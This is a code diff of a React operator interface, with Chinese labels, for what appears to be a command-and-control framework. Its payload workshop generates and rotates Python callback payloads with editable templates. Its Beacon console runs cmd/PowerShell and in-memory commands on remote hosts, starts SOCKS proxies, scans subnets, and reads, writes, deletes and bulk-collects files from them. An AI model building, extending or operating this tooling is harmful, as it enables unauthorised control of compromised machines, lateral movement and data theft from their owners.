           <div className="quick-buttons"><button className="ghost" onClick={() => applyTtlCurrent(generated.id)} disabled={!!lifecycleBusy}>{lifecycleBusy === 'ttl' ? '应用中…' : '更新 TTL'}</button><button className="ghost" onClick={() => rotateCurrent(generated.id)} disabled={!!lifecycleBusy}>{lifecycleBusy === 'rotate' ? '轮换中…' : '轮换密钥/投递'}</button><button className="ghost danger" onClick={() => revokeCurrent(generated.id)} disabled={!!lifecycleBusy}>{lifecycleBusy === 'revoke' ? '撤销中…' : '撤销载荷'}</button></div>
@@ -1387,33 +1375,63 @@ function Payloads({ listeners, embedded = false }) {
   <Panel title="活动载荷" eyebrow={`ACTIVE PAYLOADS / ${activePayloads.length}`} right={<button className="ghost" onClick={loadActive}>刷新</button>}>
     <div className="payload-active-list">
       {pagedActivePayloads.map(item => <div className="payload-active-row" key={`${item.id}:${item.token || ''}`}>
-        <div><strong>{item.name || '未命名载荷'}</strong><small>{typeLabel(item.payload_type || 'stage2')} · {item.protocol || '—'} · {item.id}</small></div>
+        <div><strong>{item.name || '未命名载荷'}</strong><small>{typeLabel(item.payload_type || 'stage2')} · {item.protocol || '—'} · {item.callback_target || `${item.host || '—'}:${item.port || '—'}`} · 模板 {item.python_template_name || item.python_template_id || '最新 Python 3'} · {item.id}</small></div>
         <code>{String(item.token || '').slice(0, 10)}{item.token ? '…' : ''}</code>
         <span className="micro">TTL: {formatExpiry(item.expires_at)}</span>
         <div className="quick-buttons"><button className="link" onClick={() => showPayload(item)}>查看</button><button className="link" onClick={() => rotateCurrent(item.id)} disabled={!!lifecycleBusy}>轮换</button><button className="link danger" onClick={() => revokeCurrent(item.id)} disabled={!!lifecycleBusy}>撤销</button></div>
       </div>)}
       {!activePayloads.length && <div className="empty">当前没有活动载荷。注册载荷和一次性载荷都会出现在这里；重启服务或撤销/过期后会清空。</div>}
     </div>
-    <div className="access-pagination payload-pagination">
-      <div className="access-page-summary">第 <strong>{payloadCurrentPage}</strong> / {payloadPageCount} 页 · 共 {activePayloads.length} 条 · 本页 {pagedActivePayloads.length} 条</div>
-      <label className="access-page-size">每页<select value={payloadPageSize} onChange={e => setPayloadPageSize(Number(e.target.value))}>{[10, 20, 50, 100, 200, 500, 1000].map(size => <option value={size} key={size}>{size}</option>)}</select>条</label>
-      <div className="access-page-nav">
-        <button className="access-page-btn" onClick={() => setPayloadPage(Math.max(1, payloadCurrentPage - 1))} disabled={payloadCurrentPage <= 1}>上一页</button>
-        {payloadPageItems.map(item => item.type === 'gap'
-          ? <span className="access-page-gap" key={item.key}>…</span>
-          : <button key={item.key} className={`access-page-btn ${item.page === payloadCurrentPage ? 'active' : ''}`} onClick={() => setPayloadPage(item.page)}>{item.page}</button>)}
-        <button className="access-page-btn" onClick={() => setPayloadPage(Math.min(payloadPageCount, payloadCurrentPage + 1))} disabled={payloadCurrentPage >= payloadPageCount}>下一页</button>
-      </div>
-      <div className="access-page-jump">
-        <span>跳至</span>
-        <input type="number" min="1" max={payloadPageCount} value={payloadPageInput} onChange={e => setPayloadPageInput(e.target.value)} onKeyDown={e => { if (e.key === 'Enter') { e.preventDefault(); jumpPayloadPage(payloadPageInput) } }} />
-        <button className="access-page-btn" onClick={() => jumpPayloadPage(payloadPageInput)}>跳转</button>
-      </div>
-    </div>
+    <ListPagination
+      className="payload-pagination"
+      currentPage={payloadCurrentPage}
+      pageCount={payloadPageCount}
+      pageSize={payloadPageSize}
+      onPageSizeChange={setPayloadPageSize}
+      pageInput={payloadPageInput}
+      onPageInputChange={setPayloadPageInput}
+      onJump={jumpPayloadPage}
+      onPageChange={setPayloadPage}
+      summary={<>第 <strong>{payloadCurrentPage}</strong> / {payloadPageCount} 页 · 共 {activePayloads.length} 条 · 本页 {pagedActivePayloads.length} 条</>}
+    />
   </Panel>
   </>
-  if (embedded) return <section className="overview-module"><div className="overview-module-head"><div><div className="eyebrow">PAYLOAD WORKSHOP</div><h2>载荷工坊</h2></div></div>{msg && <Banner text={msg} />}{body}</section>
-  return <div className="page"><header className="page-head"><div><div className="eyebrow">PAYLOAD WORKSHOP</div><h1>载荷工坊</h1><p>支持注册载荷与一次性载荷的生成、活动列表、查看、轮换、TTL 与撤销。</p></div></header>{msg && <Banner text={msg} />}{body}</div>
+  const templateModal = (templateEditorOpen && templateDetail) ? (<div className="modal-back" onClick={() => { if (!templateBusy) setTemplateEditorOpen(false) }}>
+    <div className="modal payload-template-modal" onClick={e => e.stopPropagation()}>
+      <div className="modal-head">
+        <div>
+          <div className="eyebrow">PAYLOAD TEMPLATE / {templateDetail.profile_label || templateDetail.profile}</div>
+          <h2>{templateDetail.name}</h2>
+          <p className="micro">{templateDetail.id} · {templateDetail.builtin ? (templateDetail.customized ? '内置预设（已自定义）' : '内置预设') : '自定义模板'} · 最低 Python {templateDetail.min_version || '—'} · 修改保存后用于后续生成及绑定 Beacon 的任务下发</p>
+        </div>
+        <button className="ghost" onClick={() => setTemplateEditorOpen(false)} disabled={!!templateBusy}>关闭</button>
+      </div>
+      <div className="payload-template-tabs">
+        {templateSections.map(section => <button key={section.key} type="button" className={templateSection === section.key ? 'active' : ''} onClick={() => changeTemplateSection(section.key)}>{section.label}</button>)}
+      </div>
+      <div className="payload-template-body">
+        <div className="hint">
+          {templateSection === 'runtime_template' && '阶段二载荷运行模板：需保留 CONFIG = __CONFIG_JSON__ 与 # __TRANSPORT_CODE__ 占位符；生成时会自动拼接 crypto、加密配置和协议传输代码。'}
+          {templateSection === 'bootstrap_template' && '注册载荷引导模板：需保留 CONFIG = __ONBOARD_CONFIG__ 与 # __ONBOARD_TRANSPORT_CODE__ 占位符。'}
+          {templateSection === 'onetime_template' && '一次性载荷引导模板：需保留 CONFIG = __ONETIME_CONFIG__ 与 # __ONBOARD_TRANSPORT_CODE__ 占位符。'}
+          {templateSection === 'task_prelude' && '任务下发兼容头：每次向绑定此模板的 Beacon 下发插件/脚本时自动加在源码最前面；可修正旧 Python 的兼容层。'}
+        </div>
+        <PythonEditor className="payload-template-editor" value={templateDraft} onChange={handleTemplateEditorChange} height="56vh" />
+        {templateMsg && <div className={`banner ${templateMsgTone}`}>{templateMsg}</div>}
+      </div>
+      <div className="modal-actions payload-template-actions">
+        <button type="button" className="ghost" onClick={copyTemplate} disabled={!!templateBusy}>另存为自定义模板</button>
+        <span className="micro dim">提示：修改预设后可随时点击「还原预设」恢复内置内容；自定义模板也可还原到其基础预设。</span>
+        <div className="quick-buttons">
+          <button type="button" className="ghost" onClick={() => resetTemplatePreset(templateDetail.id, true)} disabled={!!templateBusy}>{templateBusy === 'reset' ? '还原中…' : '还原预设'}</button>
+          <button type="button" className="primary" onClick={saveTemplate} disabled={!!templateBusy}>{templateBusy === 'save' ? '保存中…' : '保存模板'}</button>
+        </div>
+      </div>
+    </div>
+  </div>) : null
+  const content = <>{body}{templateModal}</>
+  if (embedded) return <section className="overview-module"><div className="overview-module-head"><div><div className="eyebrow">PAYLOAD WORKSHOP</div><h2>载荷工坊</h2></div></div>{msg && <Banner text={msg} />}{content}</section>
+  return <div className="page"><header className="page-head"><div><div className="eyebrow">PAYLOAD WORKSHOP</div><h1>载荷工坊</h1><p>支持回连 IP/URL 与端口覆盖、可编辑 Python 兼容模板、注册/一次性载荷生成、活动列表、查看、轮换、TTL 与撤销。</p></div></header>{msg && <Banner text={msg} />}{content}</div>
 }
 
 function unwrapQuotedValue(value) {
@@ -1472,7 +1490,7 @@ function commandArgs(cmdline, defaultPath) {
   const cmd = tokens[0] || ''
   const rest = tokens.slice(1)
   const args = {}
-  if (cmd === 'lexec' || cmd === 'wexec' || cmd === 'exec') {
+  if (cmd === 'lexec' || cmd === 'exec' || cmd === 'powershell') {
     args.command = rawRest
     return { cmd, args }
   }
@@ -1543,6 +1561,33 @@ function commandArgs(cmdline, defaultPath) {
     }
     if (args.port === undefined && positional[0] !== undefined) args.port = Number(positional[0])
     if (args.target === undefined && positional[1] !== undefined) args.target = positional[1]
+    return { cmd, args }
+  }
+  if (cmd === 'socksd' || cmd === 'lsocksd' || cmd === 'wsocksd') {
+    const sub = String(rest[0] || 'start').toLowerCase()
+    if (['list', 'status'].includes(sub)) {
+      args.op = sub
+      return { cmd, args }
+    }
+    if (sub === 'stop') {
+      args.op = 'stop'
+      args.server_id = rest[1] || ''
+      return { cmd, args }
+    }
+    args.op = 'start'
+    const positional = []
+    for (let i = 0; i < rest.length; i += 1) {
+      const token = rest[i]
+      if (token === '--port') args.port = Number(rest[++i] || 0)
+      else if (token === '--listen-host') args.listen_host = rest[++i] || '0.0.0.0'
+      else if (token === '--username') args.username = rest[++i] || ''
+      else if (token === '--password') args.password = rest[++i] || ''
+      else if (token === '--max-connections') args.max_connections = Number(rest[++i] || 256)
+      else if (!token.startsWith('--')) positional.push(token)
+    }
+    if (args.port === undefined && positional[0] !== undefined) args.port = Number(positional[0])
+    if (args.username === undefined && positional[1] !== undefined) args.username = positional[1]
+    if (args.password === undefined && positional[2] !== undefined) args.password = positional[2]
     return { cmd, args }
   }
   if (cmd === 'memexec' || cmd === 'lmemexec' || cmd === 'wmemexec') {
@@ -1636,7 +1681,7 @@ function commandArgs(cmdline, defaultPath) {
   }
   if (cmd === 'kill' || cmd === 'lkill' || cmd === 'wkill') { args.pid = Number(rest[0] || 0); return { cmd, args } }
   if (cmd === 'ping' || cmd === 'lping' || cmd === 'wping') { args.host = rest[0] || ''; if (rest[1]) args.ports = rest[1].split(',').map(Number); return { cmd, args } }
-  if (cmd === 'nmap' || cmd === 'lnmap' || cmd === 'wnmap') { args.host = rest[0] || ''; args.ports = rest[1] || '1-1024'; args.timeout = Number(rest[2] || 0.5); return { cmd, args } }
+  if (cmd === 'nmap' || cmd === 'lnmap' || cmd === 'wnmap') { args.host = rest[0] || ''; args.ports = rest[1] || ''; args.timeout = Number(rest[2] || 0.5); if (rest[3] !== undefined) args.workers = Number(rest[3]); return { cmd, args } }
   if (rest.length) args.path = rest[0]
   return { cmd, args }
 }
@@ -1656,7 +1701,10 @@ const COMMAND_HELP = {
   'rm': { args: 'path', placeholder: '/tmp/file' },
   'tail': { args: 'path lines', placeholder: '/var/log/syslog 50' },
   'ping': { args: 'host [ports]', placeholder: '10.0.0.1 80,443,22' },
-  'nmap': { args: 'host [ports]', placeholder: '10.0.0.1 1-1024' },
+  'nmap': { args: 'host [ports] [timeout] [workers]', placeholder: '192.168.1.0,192.168.1.1 1-65535' },
+  'exec': { args: 'command', placeholder: 'whoami 或 curl http://example.com' },
+  'powershell': { args: 'command', placeholder: 'Get-ChildItem C:\\Windows' },
+  'socksd': { args: 'port [--listen-host 地址] [--username 用户 --password 密码] | list | stop <server_id>', placeholder: '1080' },
   'luname': { args: '', placeholder: '' },
   'lps': { args: '', placeholder: '' },
   'lnetstat': { args: '', placeholder: '' },
@@ -1810,11 +1858,19 @@ async function waitTask(taskId, onUpdate, options = {}) {
   let current = null
   let lastStatus = ''
   const timeoutMs = options.timeoutMs === undefined ? 300000 : Number(options.timeoutMs || 0)
-  const deadline = timeoutMs > 0 ? Date.now() + timeoutMs : 0
+  let deadline = timeoutMs > 0 ? Date.now() + timeoutMs : 0
+  const shouldPoll = typeof options.shouldPoll === 'function' ? options.shouldPoll : null
+  const isCancelled = typeof options.isCancelled === 'function' ? options.isCancelled : null
   while (!deadline || Date.now() < deadline) {
     await new Promise(r => setTimeout(r, 1000))
-    // Pause task polling while the browser tab is hidden; continue when visible.
-    if (!isDocumentVisible()) continue
+    if (isCancelled?.()) return { ...(current || {}), cancelledClient: true }
+    // Pause task.show polling while the browser tab or owning page pane is
+    // hidden.  The task keeps running on the Beacon; polling resumes as soon
+    // as the user returns to the page.
+    if (!isDocumentVisible() || (shouldPoll && !shouldPoll())) {
+      if (deadline) deadline += 1000
+      continue
+    }
     current = await action('task.show', { task_id: taskId })
     if (current.status !== lastStatus) {
       lastStatus = current.status
@@ -1829,6 +1885,27 @@ async function runTaskAndWait(beaconId, plugin, args = {}, onUpdate) {
   const task = await action('task.create', { beacon_id: beaconId, plugin, args })
   onUpdate?.({ ...task, phase: 'created' })
   return waitTask(task.id, onUpdate)
+}
+
+const ActivePaneContext = React.createContext(true)
+
+function usePaneActive() {
+  return React.useContext(ActivePaneContext)
+}
+
+function useActivePolling(callback, intervalMs, active = true) {
+  useEffect(() => {
+    if (!active) return undefined
+    const run = () => { if (isDocumentVisible()) void callback?.() }
+    run()
+    const id = setInterval(run, intervalMs)
+    const onVisibility = () => { if (isDocumentVisible()) run() }
+    document.addEventListener('visibilitychange', onVisibility)
+    return () => {
+      clearInterval(id)
+      document.removeEventListener('visibilitychange', onVisibility)
+    }
+  }, [active, intervalMs, callback])
 }
 
 const KeepAlivePane = React.memo(function KeepAlivePane({ active, children, baseClass = 'persistent-page', className = '' }) {
@@ -1863,7 +1940,7 @@ const KeepAlivePane = React.memo(function KeepAlivePane({ active, children, base
     if (!target || target.nodeType !== 1 || typeof target.scrollTop !== 'number') return
     scrollPositionsRef.current.set(target, { top: target.scrollTop, left: target.scrollLeft })
   }
-  return <div className={`${baseClass} ${active ? 'active' : ''} ${className}`.trim()} onScrollCapture={rememberScroll}>{children}</div>
+  return <ActivePaneContext.Provider value={Boolean(active)}><div className={`${baseClass} ${active ? 'active' : ''} ${className}`.trim()} onScrollCapture={rememberScroll}>{children}</div></ActivePaneContext.Provider>
 })
 
 function LineFilter({ entries, filter, setFilter, nextFilter, setNextFilter }) {
@@ -1958,6 +2035,11 @@ function buildQuickTemplateCommand(item, values, platform, cwd) {
 }
 
 function BeaconConsole({ beacon, plugins, listeners, onBack }) {
+  const paneActive = usePaneActive()
+  const paneActiveRef = useRef(paneActive)
+  const mountedRef = useRef(true)
+  paneActiveRef.current = paneActive
+  useEffect(() => () => { mountedRef.current = false }, [])
   const [tab, setTab] = useState('terminal')
   const [beaconInfo, setBeaconInfo] = useState(beacon)
   const [beaconSettings, setBeaconSettings] = useState({ fast_interval: 5, slow_interval: 30, finish_delay: 5, jitter: 0.2, max_concurrent_tasks: 8, current_interval: 5 })
@@ -2046,15 +2128,11 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   }, [])
   const loadTaskHistory = useCallback(async () => {
     try {
-      const tasks = await action('task.list', { beacon_id: beacon.id, limit: 30, compact: true, output_limit: 0 })
+      const tasks = await action('task.list', { beacon_id: beacon.id, limit: 50, compact: true, output_limit: 0 })
       setTaskHistory((tasks || []).reverse())
     } catch { /* transient refresh errors are shown by the main app */ }
   }, [beacon.id])
-  useEffect(() => {
-    loadTaskHistory()
-    const id = setInterval(() => { if (isDocumentVisible()) loadTaskHistory() }, 8000)
-    return () => clearInterval(id)
-  }, [loadTaskHistory])
+  useActivePolling(loadTaskHistory, 8000, paneActive)
   const recordHistory = async (command, kind = 'command') => {
     await localFetch('/api/local/history', {
       method: 'POST',
@@ -2091,11 +2169,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       }
     } catch (err) { setSettingsMsg(err.message) }
   }, [beacon.id])
-  useEffect(() => {
-    loadBeaconInfo()
-    const id = setInterval(() => { if (isDocumentVisible()) loadBeaconInfo() }, 1000)
-    return () => clearInterval(id)
-  }, [loadBeaconInfo])
+  useActivePolling(loadBeaconInfo, 1000, paneActive && tab === 'control')
   const updateBeaconSetting = (key, value) => {
     setSettingsDirty(true)
     setBeaconSettings(prev => ({ ...prev, [key]: value }))
@@ -2150,7 +2224,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     try {
       const taskRecord = await action('file.list', { beacon_id: beacon.id, path: target })
       setFileMsg(`任务已下发 · ${taskRecord.id} · 等待 Beacon 领取…`)
-      const task = await waitTask(taskRecord.id, state => {
+      const task = await waitConsoleTask(taskRecord.id, state => {
         if (state.status === 'dispatched') setFileMsg(`Beacon 已获取任务 · 正在读取目录…`)
       })
       if (task.timedOut) { setFileMsg(`等待超时 · 当前状态：${task.status || 'unknown'} · 请检查 Beacon 是否在线`)
@@ -2161,12 +2235,12 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       }
     } catch (err) { setFileMsg(err.message) } finally { setBusy(false) }
   }, [beacon.id, path])
-  useEffect(() => { if (tab === 'files' && !entries.length) loadDir('.') }, [tab])
+  useEffect(() => { if (paneActive && tab === 'files' && !entries.length) loadDir('.') }, [paneActive, tab])
 
   const loadChildDir = async (target) => {
     try {
       const taskRecord = await action('file.list', { beacon_id: beacon.id, path: target })
-      const task = await waitTask(taskRecord.id, state => {
+      const task = await waitConsoleTask(taskRecord.id, state => {
         if (state.status === 'dispatched') setFileMsg(`Beacon 已获取任务 · 正在展开 ${target}…`)
       })
       if (task.timedOut) throw new Error(`展开目录等待超时：${taskRecord.id}`)
@@ -2192,7 +2266,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     try {
       const taskRecord = await action('file.read', { beacon_id: beacon.id, path: entry.path, length: 4 * 1024 * 1024 })
       setFileMsg(`任务已下发 · ${taskRecord.id} · 等待 Beacon 领取…`)
-      const task = await waitTask(taskRecord.id, state => {
+      const task = await waitConsoleTask(taskRecord.id, state => {
         if (state.status === 'dispatched') setFileMsg('Beacon 已获取任务 · 正在读取文件…')
       })
       if (task.timedOut) { setFileMsg(`等待超时 · 当前状态：${task.status || 'unknown'} · 请检查 Beacon 是否在线`)
@@ -2213,7 +2287,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     try {
       const taskRecord = await action('file.write', { beacon_id: beacon.id, path: selectedFile.path, content: fileEdit })
       setFileMsg(`任务已下发 · ${taskRecord.id} · 等待 Beacon 领取…`)
-      const task = await waitTask(taskRecord.id, state => {
+      const task = await waitConsoleTask(taskRecord.id, state => {
         if (state.status === 'dispatched') setFileMsg('Beacon 已获取任务 · 正在写入文件…')
       })
       if (task.timedOut) setFileMsg(`等待超时 · 当前状态：${task.status || 'unknown'} · 请检查 Beacon 是否在线`)
@@ -2239,7 +2313,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     setCreateFileBusy(true); setFileMsg('')
     try {
       const taskRecord = await action('file.write', { beacon_id: beacon.id, path: targetPath, content: createFileContent, mode: 'overwrite' })
-      const task = await waitTask(taskRecord.id, state => {
+      const task = await waitConsoleTask(taskRecord.id, state => {
         if (state.status === 'dispatched') setFileMsg(`Beacon 已获取任务 · 正在创建 ${targetPath}`)
       })
       if (task.timedOut) throw new Error(`创建文件等待超时：${taskRecord.id}`)
@@ -2276,7 +2350,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       try {
         const taskRecord = await action('task.create', { beacon_id: beacon.id, plugin: 'rm', args: { path: target.path, recursive: target.kind === 'dir' } })
         setFileMsg(`删除任务已下发，等待 Beacon 执行：${target.path}`)
-        const task = await waitTask(taskRecord.id, state => {
+        const task = await waitConsoleTask(taskRecord.id, state => {
           if (state.status === 'dispatched') setFileMsg(`Beacon 正在删除：${target.path}`)
           else if (state.status === 'queued') setFileMsg(`删除任务排队中：${target.path}`)
         })
@@ -2324,7 +2398,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
           beacon_id: beacon.id, path: targetPath, offset,
           mode: offset === 0 ? 'start' : 'append', content_b64,
         })
-        const task = await waitTask(result.task.id, state => {
+        const task = await waitConsoleTask(result.task.id, state => {
           if (state.status === 'dispatched') setFileMsg(`上传 ${upload.name}: Beacon 正在写入 ${offset + chunk.size}/${upload.size} B`)
         })
         if (task.timedOut) throw new Error(`上传分块等待超时：${result.task.id}`)
@@ -2409,7 +2483,7 @@ except Exception as exc:
     while (true) {
       if (++chunkCount > 65536) throw new Error('下载分片数量超过上限，已中止')
       const taskRecord = await action('file.download', { beacon_id: beacon.id, path: targetPath, offset, length: DOWNLOAD_CHUNK_BYTES })
-      const task = await waitTask(taskRecord.id)
+      const task = await waitConsoleTask(taskRecord.id)
       if (task.timedOut) throw new Error('下载任务等待超时')
       if (task.status !== 'succeeded') throw new Error(task.error || `下载失败：${task.status || 'unknown'}`)
       const data = normalizeTaskData(task)
@@ -2441,7 +2515,7 @@ except Exception as exc:
     const collect = await action('file.collect', { beacon_id: beacon.id, path: targetPath })
     const taskId = collect?.task?.id
     if (!taskId) throw new Error('服务端未返回文件收集任务 ID')
-    const task = await waitTask(taskId, state => {
+    const task = await waitConsoleTask(taskId, state => {
       if (state.status === 'dispatched' && onState) onState(`Beacon 正在上传 ${label} 到服务端…`)
     })
     if (task.timedOut) throw new Error('文件收集等待超时')
@@ -2531,7 +2605,7 @@ except Exception as exc:
       const source = buildFolderArchiveSource(rootPath)
       const packRecord = await action('script.run', { beacon_id: beacon.id, source })
       setFileMsg(`目录扫描与打包任务已下发 · ${packRecord.id}`)
-      const packTask = await waitTask(packRecord.id, state => {
+      const packTask = await waitConsoleTask(packRecord.id, state => {
         if (state.status === 'dispatched') setFileMsg('Beacon 正在递归扫描并打包目录…')
       })
       if (packTask.timedOut) throw new Error('目录打包等待超时')
@@ -2582,7 +2656,7 @@ except Exception as exc:
       if (archivePath) {
         try {
           const cleanTask = await action('task.create', { beacon_id: beacon.id, plugin: 'rm', args: { path: archivePath, recursive: false } })
-          await waitTask(cleanTask.id)
+          await waitConsoleTask(cleanTask.id)
         } catch { /* best-effort target temp cleanup */ }
       }
       setBusy(false)
@@ -2623,6 +2697,12 @@ except Exception as exc:
     }
   }
 
+  const waitConsoleTask = useCallback((taskId, onUpdate, options = {}) => waitTask(taskId, onUpdate, {
+    ...options,
+    shouldPoll: () => mountedRef.current && paneActiveRef.current,
+    isCancelled: () => !mountedRef.current,
+  }), [])
+
   const trackCommandTask = async (entryId, taskRecord) => {
     const taskId = taskRecord?.id || taskRecord?.task_id || ''
     setParallelTaskCount(count => count + 1)
@@ -2630,7 +2710,7 @@ except Exception as exc:
     updateTaskStatus(entryId, `已下发 · ${taskId}`)
     updateOutput(entryId, '等待 Beacon 回连领取任务…')
     try {
-      const done = await waitTask(taskId, state => {
+      const done = await waitConsoleTask(taskId, state => {
         if (state.status === 'dispatched') {
           updateTaskStatus(entryId, `Beacon 已获取 · ${taskId}`)
           updateOutput(entryId, 'Beacon 正在执行…')
@@ -2751,7 +2831,9 @@ except Exception as exc:
       return
     }
     try {
-      const task = await action('task.create', { beacon_id: beacon.id, plugin: cmd, args })
+      // Keep the exact command line in server task history so a full browser
+      // reload still restores an identifiable command alongside its result.
+      const task = await action('task.create', { beacon_id: beacon.id, plugin: cmd, args, display: cmdline })
       void trackCommandTask(entry.id, task)
     } catch (err) {
       updateOutput(entry.id, err.message)
@@ -2825,7 +2907,7 @@ except Exception as exc:
       setPySubmitting(false)
       tracking = true
       setParallelTaskCount(count => count + 1)
-      const done = await waitTask(task.id, state => {
+      const done = await waitConsoleTask(task.id, state => {
         if (state.status === 'dispatched') {
           updateTaskStatus(entry.id, `Beacon 已获取任务 · ${task.id}`)
           updateOutput(entry.id, 'Beacon 正在执行脚本…')
@@ -2916,24 +2998,28 @@ except Exception as exc:
       { label: '主机存活', command: 'ping', description: '对目标主机进行连通性探测。', params: [
         { key: 'host', label: '目标主机 / IP', hint: '例如 192.168.1.1 或 example.com。', default: '127.0.0.1' },
       ], build: v => `ping ${shellQuote(v.host || '127.0.0.1')}` },
-      { label: '端口扫描', command: 'nmap', description: '扫描目标主机的端口范围。', params: [
-        { key: 'host', label: '目标主机 / IP', hint: '要扫描的主机名或 IP。', default: '127.0.0.1' },
-        { key: 'ports', label: '端口范围', hint: '例如 1-1024 或 22,80,443。', default: '1-1024' },
-      ], build: v => `nmap ${shellQuote(v.host || '127.0.0.1')} ${shellQuote(v.ports || '1-1024')}` },
-      { label: '常用端口', command: 'nmap', description: '扫描 22/80/443/445/3389 等常用端口。', params: [
-        { key: 'host', label: '目标主机 / IP', hint: '要扫描的主机名或 IP。', default: '127.0.0.1' },
-      ], build: v => `nmap ${shellQuote(v.host || '127.0.0.1')} 22,80,443,445,3389` },
+      { label: '端口扫描', command: 'nmap', description: '扫描一个或多个主机/IP 范围的端口；端口留空时自动扫描常见端口。', params: [
+        { key: 'host', label: '目标主机 / IP / 范围', hint: '支持 example.com、192.168.1.0,192.168.1.1、192.168.1.100-200。', default: '127.0.0.1' },
+        { key: 'ports', label: '端口列表 / 范围（留空扫常见端口）', hint: '支持 1,2,3、1,2-4、2-4、1-65535；留空扫描常见端口。', default: '' },
+      ], build: v => {
+        const host = String(v.host || '127.0.0.1').trim()
+        const ports = String(v.ports || '').trim()
+        return ports ? `nmap ${shellQuote(host)} ${shellQuote(ports)}` : `nmap ${shellQuote(host)}`
+      } },
     ] },
     { id: 'tools', label: '工具', items: [
-      { label: beacon.platform === 'windows' ? '直接执行命令（Windows）' : 'Bash 命令', command: 'exec', description: beacon.platform === 'windows' ? 'Windows 默认进程内执行内置命令或直接 CreateProcess；可选 cmd 或 powershell。' : '在目标主机执行一条系统命令。', params: [
-        { key: 'command', label: beacon.platform === 'windows' ? '命令或程序路径' : 'Shell 命令', hint: beacon.platform === 'windows' ? '例如 whoami、C:\\tools\\app.exe --help 或带引号的 C:\\Program Files\\app.exe；管道/重定向请选择 cmd 或 powershell。' : '原样传递给目标系统 shell，例如 id 或 whoami。', default: beacon.platform === 'windows' ? 'whoami' : 'id' },
-        ...(beacon.platform === 'windows' ? [{ key: 'shell', label: '执行方式', hint: 'direct（默认，直接 CreateProcess）、cmd 或 powershell', default: 'direct' }] : []),
+      { label: beacon.platform === 'windows' ? 'CMD 命令执行（Windows）' : 'Bash 命令', command: 'exec', description: beacon.platform === 'windows' ? '通过 cmd.exe /d /s /c 执行命令；保留反斜杠与 URL，不支持 PowerShell。' : '在目标主机通过 /bin/bash -lc 执行系统命令。', params: [
+        { key: 'command', label: beacon.platform === 'windows' ? 'CMD 命令' : 'Shell 命令', hint: beacon.platform === 'windows' ? '例如 whoami、dir C:\\Windows、curl http://example.com；支持管道和重定向。' : '原样传递给目标系统 shell，例如 id 或 whoami。', default: beacon.platform === 'windows' ? 'whoami' : 'id' },
       ], build: v => {
-        const command = String(v.command || (beacon.platform === 'windows' ? 'whoami' : 'id')).trim()
-        const shell = String(v.shell || '').trim()
-        if (beacon.platform === 'windows' && shell && shell.toLowerCase() !== 'direct') return `exec --shell ${shell} ${command}`
+        const command = String(v.command || (beacon.platform === 'windows' ? 'whoami' : 'id'))
         return `exec ${command}`
       } },
+      ...(beacon.platform === 'windows' ? [{ label: 'PowerShell 命令执行（Windows）', command: 'powershell', description: '通过 PowerShell 执行命令；保留反斜杠与 URL，支持 PowerShell 语法。', params: [
+        { key: 'command', label: 'PowerShell 命令', hint: '例如 Get-Process、Get-ChildItem C:\\Windows、Invoke-WebRequest http://example.com。', default: 'Get-Process' },
+      ], build: v => {
+        const command = String(v.command || 'Get-Process')
+        return `powershell ${command}`
+      } }] : []),
       { label: '磁盘使用', command: 'df', description: '查看磁盘空间使用情况。', params: [
         { key: 'path', label: '磁盘路径', hint: '要查询的挂载点或路径。', default: '/' },
       ], build: v => `df ${shellQuote(v.path || '/')}` },
@@ -3162,6 +3248,8 @@ except Exception as exc:
         <div><span>用户</span><strong>{beaconInfo.username || '—'}</strong></div>
         <div><span>回连 IP</span><strong>{beaconInfo.remote_ip || beaconInfo.client_ip || '—'}</strong></div>
         <div><span>Python</span><strong>{beaconInfo.python_version || '—'}</strong></div>
+        <div><span>载荷模板</span><strong>{beaconInfo.python_template_name || beaconInfo.python_template_id || '—'}{beaconInfo.python_profile ? ` · ${beaconInfo.python_profile}` : ''}</strong></div>
+        <div><span>回连目标</span><strong>{beaconInfo.callback_target || '—'}</strong></div>
         <div><span>当前目录</span><code>{beaconInfo.cwd || '—'}</code></div>
         <div><span>状态</span><strong><Status status={beaconInfo.status} /></strong></div>
         <div><span>移除次数</span><strong>{beaconInfo.reactivation_count || 0}</strong></div>
@@ -3260,8 +3348,8 @@ except Exception as exc:
   }, [tab])
 
   return <div className="page beacon-page">
-    <header className="page-head"><div><button className="link" onClick={onBack}>← 返回</button><div className="eyebrow">BEACON WORKSPACE</div><h1>{beacon.hostname}<span>_</span></h1><p>{beacon.id} · {beacon.platform} · {beacon.protocol} · {beacon.username} · 回连IP {beacon.remote_ip || beacon.client_ip || '—'}</p></div><Status status={beacon.status} /></header>
-    {beaconInfo.status !== 'online' && <Banner text="Beacon 当前离线：任务不会立即执行。请等待心跳恢复后再下发，或重新生成载荷上线。" tone="error" />}
+    <header className="page-head"><div><button className="link" onClick={onBack}>← 返回</button><div className="eyebrow">BEACON WORKSPACE</div><h1>{beacon.hostname}<span>_</span></h1><p>{beacon.id} · {beacon.platform} · 权限 {beaconPrivilegeLabel(beaconPrivilegeLevel(beacon))} · {beacon.protocol} · {beacon.username} · 回连IP {beacon.remote_ip || beacon.client_ip || '—'}</p></div><Status status={beacon.status} /></header>
+    {(beacon?.status || beaconInfo.status) !== 'online' && <Banner text="Beacon 当前离线：任务不会立即执行。请等待心跳恢复后再下发，或重新生成载荷上线。" tone="error" />}
     <div className="workspace-tabs"><button className={tab === 'terminal' ? 'active' : ''} onClick={() => setTab('terminal')}>⌘ 命令界面</button><button className={tab === 'files' ? 'active' : ''} onClick={() => setTab('files')}>▤ 文件编辑界面</button><button className={tab === 'control' ? 'active' : ''} onClick={() => setTab('control')}>◈ Beacon 控制</button></div>
     <KeepAlivePane active={tab === 'terminal'} baseClass="beacon-tab-pane">
     <div className="command-workspace">
@@ -3275,11 +3363,13 @@ except Exception as exc:
             <div className="hint">Tab 补全 · ↑/↓ 本地命令历史 · 支持连续下发并行任务 · 输入 help &lt;插件&gt; 查看中文说明（不下发载荷）· clear 清屏{parallelTaskCount > 0 ? ` · 并行执行中 ${parallelTaskCount}` : ''} · 正则筛选仅影响显示{queueMsg && <span className="queue-stop-msg"> · {queueMsg}</span>}</div>
           </div>
         </Panel>
